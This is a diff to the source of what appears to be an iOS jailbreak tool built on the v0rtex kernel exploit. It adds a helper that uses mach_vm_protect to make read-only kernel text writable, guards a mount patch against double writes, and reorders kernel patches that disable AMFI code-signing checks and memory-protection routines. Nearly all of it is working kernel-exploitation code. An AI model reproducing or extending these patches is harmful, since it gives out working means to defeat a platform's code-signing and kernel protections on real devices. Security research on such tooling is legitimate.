@@ -7,6 +7,7 @@
 #import <spawn.h>
 #import <sys/wait.h>
 #import <sys/mount.h>
+#import <sys/mman.h>
 #import <string.h>
 #import <stdlib.h>
 #import <CommonCrypto/CommonDigest.h>
@@ -17,6 +18,7 @@ extern char **environ;
 extern int extract_tgz(const char *archive, const char *dst);
 extern kern_return_t mach_vm_read_overwrite(vm_map_t, mach_vm_address_t, mach_vm_size_t, mach_vm_address_t, mach_vm_size_t*);
 extern kern_return_t mach_vm_write(vm_map_t, mach_vm_address_t, vm_offset_t, mach_msg_type_number_t);
+extern kern_return_t mach_vm_protect(vm_map_t, mach_vm_address_t, mach_vm_size_t, boolean_t, vm_prot_t);
 
 struct item { const char *name; const char *sha256; };
 static struct item items[] = {
@@ -32,6 +34,7 @@ static struct item items[] = {
 
 static unsigned char *g_data;
 static unsigned g_len;
+static int g_prot_test;
 
 static const char *STAGE0_NAME = "__stage0.tar";
 static const char *PROCYON_NAME = "__procyon.tar";
@@ -114,8 +117,22 @@ static int kread32(task_t tfp0, kptr_t kbase, uint32_t pa, uint32_t *out)
     return (kr == KERN_SUCCESS && got == 4) ? 0 : -1;
 }
 
+/* Kernel text is mapped read-only.  A bare mach_vm_write to it is not a
+   clean error: the store faults in the kernel and panics (observed at
+   mount_patch+1, far=0x...30e3).  Make the page writable first; if that
+   fails, do not write. */
+static int kprotect(task_t tfp0, kptr_t kbase, uint32_t pa, unsigned n, vm_prot_t prot)
+{
+    mach_vm_address_t lo = kva_of(kbase, pa) & ~0xfffu;
+    mach_vm_address_t hi = (kva_of(kbase, pa) + n + 0xfffu) & ~0xfffu;
+    kern_return_t kr = mach_vm_protect(tfp0, lo, hi - lo, FALSE, prot);
+    return kr == KERN_SUCCESS ? 0 : -1;
+}
+
 static int kwrite_buf(task_t tfp0, kptr_t kbase, uint32_t pa, const void *buf, unsigned n)
 {
+    if (kprotect(tfp0, kbase, pa, n, VM_PROT_READ | VM_PROT_WRITE | VM_PROT_EXECUTE) != 0)
+        return -2;
     kern_return_t kr = mach_vm_write(tfp0, (mach_vm_address_t)kva_of(kbase, pa),
                                      (vm_offset_t)buf, (mach_msg_type_number_t)n);
     return kr == KERN_SUCCESS ? 0 : -1;
@@ -134,6 +151,12 @@ static void patch_mount(task_t tfp0, kptr_t kbase)
 {
     uint32_t before = 0, after = 0;
     kread32(tfp0, kbase, P_MOUNT_PATCH, &before);
+    /* unpatched 0xf01ad040 (beq) -> patched 0xf01ae040 (b).  Without this
+       guard a second write to the now read-only text panics the kernel. */
+    if (((before >> 8) & 0xff) == 0xe0) {
+        NSLog(@"TESSERA-MOUNTPATCH already=0x%08x", (unsigned)before);
+        return;
+    }
     int r = kwrite8(tfp0, kbase, P_MOUNT_PATCH + 1, 0xe0);
     kread32(tfp0, kbase, P_MOUNT_PATCH, &after);
     NSLog(@"TESSERA-MOUNTPATCH w=%d before=0x%08x after=0x%08x", r, (unsigned)before, (unsigned)after);
@@ -182,7 +205,6 @@ static int apply_amfi_patches(task_t tfp0, kptr_t kbase)
     bad += kwrite32(tfp0, kbase, P_ICHD2, 1) != 0;
     bad += kwrite32(tfp0, kbase, 0x800844e2u, 0x0b01f04fu) != 0;   /* vm_fault_enter */
     bad += kwrite32(tfp0, kbase, 0x8008b8ecu, 0xbf00bf00u) != 0;   /* vm_map_enter */
-    bad += kwrite32(tfp0, kbase, 0x8009199cu, 0xbf00bf00u) != 0;   /* vm_map_protect */
     bad += kwrite16(tfp0, kbase, P_CS_REQUIRE_LV, 0x2000) != 0;
     bad += kwrite32(tfp0, kbase, P_CSOPS, 0xbf00bf00u) != 0;
     bad += kwrite16(tfp0, kbase, P_CSOPS + 4, 0xbf00) != 0;
@@ -202,6 +224,10 @@ static int apply_amfi_patches(task_t tfp0, kptr_t kbase)
     bad += knop16(tfp0, kbase, P_AMFI_ENT, 3);
     bad += kwrite16(tfp0, kbase, P_AMFI_ENT + 6, 0x2001) != 0;
     bad += knop16(tfp0, kbase, P_AMFI_VNODE_EXEC, 6);
+
+    /* Last: our text-write primitive is mach_vm_protect, so keep that
+       function unpatched until every other site is done. */
+    bad += kwrite32(tfp0, kbase, 0x8009199cu, 0xbf00bf00u) != 0;   /* vm_map_protect */
 
     uint32_t a = 0, b = 0;
     kread32(tfp0, kbase, P_AMFI_VNODE_EXEC, &a);
@@ -243,6 +269,18 @@ static kern_return_t v0_cb(task_t tfp0, kptr_t kbase, void *data)
                                               (mach_vm_address_t)&magic, &outsize);
     NSLog(@"TESSERA-CB tfp0=0x%x kbase=0x%x kr=%d magic=0x%x uid=%d euid=%d payload=%u",
           (unsigned)tfp0, (unsigned)kbase, (int)kr, magic, getuid(), geteuid(), g_len);
+
+    if (g_prot_test) {
+        uint32_t before = 0, after = 0;
+        kread32(tfp0, kbase, P_MOUNT_PATCH, &before);
+        int p = kprotect(tfp0, kbase, P_MOUNT_PATCH, 4,
+                         VM_PROT_READ | VM_PROT_WRITE | VM_PROT_EXECUTE);
+        int w = kwrite8(tfp0, kbase, P_MOUNT_PATCH + 1, 0xe0);
+        kread32(tfp0, kbase, P_MOUNT_PATCH, &after);
+        NSLog(@"TESSERA-PROTTEST prot=%d write=%d before=0x%08x after=0x%08x",
+              p, w, (unsigned)before, (unsigned)after);
+        return KERN_SUCCESS;
+    }
 
     setenv("PATH", "/usr/bin:/bin:/usr/sbin:/sbin", 1);
     const char *tmp = getenv("TMPDIR");
@@ -376,6 +414,16 @@ int run_v0rtex_payload(unsigned char *data, unsigned len)
     NSLog(@"VSTEP post-v0rtex kr=%d", (int)kr);
     NSLog(@"V0RTEX-DONE kr=%d", (int)kr);
     return (int)kr;
+}
+
+/* Proves the stock-path text primitive: mach_vm_protect(kern_text, RWX)
+   then a byte write to mount_patch+1.  Same value the exploit would write,
+   so it is a no-op on an already-patched boot. */
+__attribute__((visibility("default")))
+int tessera_prot_test(void)
+{
+    g_prot_test = 1;
+    return run_v0rtex_payload(0, 0);
 }
 
 /* Mapper self-test: exercises the relocated image, its binds and file I/O
